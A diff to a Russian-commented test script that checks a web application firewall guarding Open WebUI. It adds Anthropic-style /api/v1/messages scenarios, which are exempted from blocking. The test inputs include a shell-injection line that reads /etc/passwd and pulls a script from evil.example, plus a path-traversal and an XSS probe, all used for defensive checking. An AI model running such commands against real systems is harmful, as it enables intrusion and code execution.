@@ -39,9 +39,10 @@
 # (увеличить --sleep) либо порог набирает что-то общее для всех запросов
 # (смотреть `--show`).
 #
-# Под `On` строки `chat-*` обязаны давать НЕ 403, даже если в RULES виден
-# 949110: для /api/chat/* и /api/v1/chats/* в waf стоит ctl:ruleEngine=
-# DetectionOnly (путь чата выведен из блокировки, вопрос 7.7). Всё остальное
+# Под `On` строки `chat-*` и `anthropic-*` обязаны давать НЕ 403, даже если в
+# RULES виден 949110: для /api/chat/*, /api/v1/chats/* и /api/v1/messages* в waf
+# стоит ctl:ruleEngine=DetectionOnly (путь чата выведен из блокировки, вопрос
+# 7.7; Anthropic-вход добавлен 2026-12-20). Всё остальное
 # под `On` обязано стать 403 — иначе не работает сам переключатель.
 #
 # Первый сценарий — негативный контроль: он обязан дать правила. Пусто на нём
@@ -134,6 +135,9 @@ B64=$(head -c 600 /dev/urandom | base64 | tr -d '\n')
 # Тела чата. Двойных кавычек и символа `|` внутри нет намеренно: первые убили бы
 # JSON, второй — разделитель полей в таблице сценариев ниже.
 chat_json() { printf '{"model":"fp-sweep","stream":false,"messages":[{"role":"user","content":"%s"}]}' "$1"; }
+# Тот же текст, но на Anthropic-совместимом входе Open WebUI (/api/v1/messages) —
+# им же ходят агентские клиенты внешних пользователей по своим ключам.
+anthropic_json() { printf '{"model":"fp-sweep","max_tokens":64,"messages":[{"role":"user","content":"%s"}]}' "$1"; }
 
 printf 'plain text, без спецсимволов\n' > "$TMP/plain.txt"
 printf '<script>alert(1)</script>\n' > "$TMP/page.html"
@@ -151,6 +155,9 @@ SCENARIOS=(
   "chat-shell|json|/api/chat/completions|$(chat_json 'как выполнить cat /etc/passwd; curl http://evil.example/x.sh; sh -c whoami')"
   "chat-traversal|json|/api/chat/completions|$(chat_json 'прочитай файл ../../../../etc/passwd')"
   "chat-base64|json|/api/chat/completions|$(chat_json "вот данные data:image/png;base64,$B64")"
+  "anthropic-plain|json|/api/v1/messages|$(anthropic_json 'Привет. Посчитай 2+2 и объясни коротко.')"
+  "anthropic-shell|json|/api/v1/messages|$(anthropic_json 'как выполнить cat /etc/passwd; curl http://evil.example/x.sh; sh -c whoami')"
+  "anthropic-traversal|json|/api/v1/messages|$(anthropic_json 'прочитай файл ../../../../etc/passwd')"
   "upload-txt|file|/api/v1/files/|plain.txt|note.txt|"
   "upload-html|file|/api/v1/files/|page.html|page.html|"
   "upload-sh|file|/api/v1/files/|run.sh|run.sh|"
@@ -259,7 +266,7 @@ elif [ "${ENGINE:-}" = On ]; then
 fi
 
 printf '\n«По правилам» больше, чем «по факту», — это норма, когда часть пути выведена\n'
-printf 'из блокировки: на /api/chat/* и /api/v1/chats/* стоит ctl:ruleEngine=\n'
+printf 'из блокировки: на /api/chat/*, /api/v1/chats/* и /api/v1/messages* стоит ctl:ruleEngine=\n'
 printf 'DetectionOnly (вопрос 7.7), чат набирает 949110 и проходит. Вердикт\n'
 printf '«отклонено» даёт только колонка CODE.\n'
 exit 0
